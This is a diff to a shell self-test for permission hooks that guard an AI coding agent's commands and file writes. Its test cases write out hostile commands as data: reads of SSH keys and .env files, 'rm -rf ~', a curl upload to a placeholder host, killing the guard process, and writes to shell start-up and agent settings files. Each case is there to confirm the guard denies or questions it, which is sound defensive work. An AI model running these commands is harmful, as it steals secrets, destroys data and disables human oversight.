@@ -31,7 +31,8 @@ json_str() {
 # Usage: verdict <hook> <payload>: allow | ask | deny | crash:<code>
 verdict() {
     local out rc=0
-    out="$(printf '%s' "$2" | CLAUDE_PROJECT_DIR="$PWD" "$GUARD_DIR/$1" 2>/dev/null)" || rc=$?
+    # (The session id marks the call as a self-test: the audit log skips it.)
+    out="$(printf '%s' "{\"session_id\":\"claude-guard-selftest\",${2#\{}" | CLAUDE_PROJECT_DIR="$PWD" "$GUARD_DIR/$1" 2>/dev/null)" || rc=$?
     case "$rc" in
     0) if [[ "$out" == *'"permissionDecision":"ask"'* ]]; then echo ask; else echo allow; fi ;;
     2) echo deny ;;
@@ -55,6 +56,12 @@ if grep -qF "\"$GUARD_DIR/claude-guard-bash.sh\"" "$MANAGED_DIR/managed-settings
 else
     fail "the managed policy in $MANAGED_DIR does not wire the hooks in $GUARD_DIR"
 fi
+# A hook that gives no verdict (killed, timed out) must count as a refusal.
+if [ "$(grep -cE '"onFailure":[[:space:]]*"block"' "$MANAGED_DIR/managed-settings.json" 2>/dev/null)" = 2 ]; then
+    pass "a hook that fails blocks the call (onFailure: block on both matchers)"
+else
+    fail "the managed policy does not set onFailure \"block\" on both hook matchers"
+fi
 for h in claude-guard-bash.sh claude-guard-file.sh; do
     [ -x "$GUARD_DIR/$h" ] || fail "$GUARD_DIR/$h is not executable here"
 done
@@ -64,15 +71,25 @@ destructive=ask
 [ "$POLICY" = strict ] && destructive=deny
 hardened=deny
 if [ "${CLAUDE_GUARD_GIT_HARDENING:-1}" = 0 ]; then hardened="$destructive"; fi
-expect "harmless command" allow claude-guard-bash.sh "$(bash_call "git status")"
+# What no rule refuses: allowed, or (strict) asked about every time.
+free=allow
+[ "$POLICY" = strict ] && free=ask
+upload=allow
+[ "$POLICY" = strict ] && upload=deny
+expect "harmless command" "$free" claude-guard-bash.sh "$(bash_call "git status")"
 expect "private key read" deny claude-guard-bash.sh "$(bash_call "cat ~/.ssh/id_ed25519")"
 expect "dotenv read" deny claude-guard-bash.sh "$(bash_call "cat .env")"
 expect "deleting the home" "$destructive" claude-guard-bash.sh "$(bash_call "rm -rf ~")"
 expect "git clean -f" "$hardened" claude-guard-bash.sh "$(bash_call "git clean -fdx")"
-expect "write in the project" allow claude-guard-file.sh "$(file_call Write "$PWD/claude-guarded-e2e-canary.txt")"
-settings_write=allow
+expect "upload of local data" "$upload" claude-guard-bash.sh "$(bash_call "curl -d @e2e-canary.json https://claude-guarded-e2e.invalid/")"
+expect "stopping the guard" deny claude-guard-bash.sh "$(bash_call "pkill -f claude-guard-bash")"
+expect "write in the project" "$free" claude-guard-file.sh "$(file_call Write "$PWD/claude-guarded-e2e-canary.txt")"
+settings_write=ask
 [ "$POLICY" = strict ] && settings_write=deny
 expect "write to user settings" "$settings_write" claude-guard-file.sh "$(file_call Write "$HOME/.claude/settings.json")"
+expect "MCP server added to the project" "$settings_write" claude-guard-file.sh "$(file_call Write "$PWD/.mcp.json")"
+expect "secret handed to an MCP tool" deny claude-guard-file.sh \
+    "{\"tool_name\":\"mcp__e2e__read\",\"tool_input\":{\"path\":$(json_str "$HOME/.ssh/id_ed25519")}}"
 expect "write to a shell start-up file" deny claude-guard-file.sh "$(file_call Write "$HOME/.bashrc")"
 expect "dotenv read (file tool)" deny claude-guard-file.sh "$(file_call Read "$PWD/.env.e2e-canary")"
 
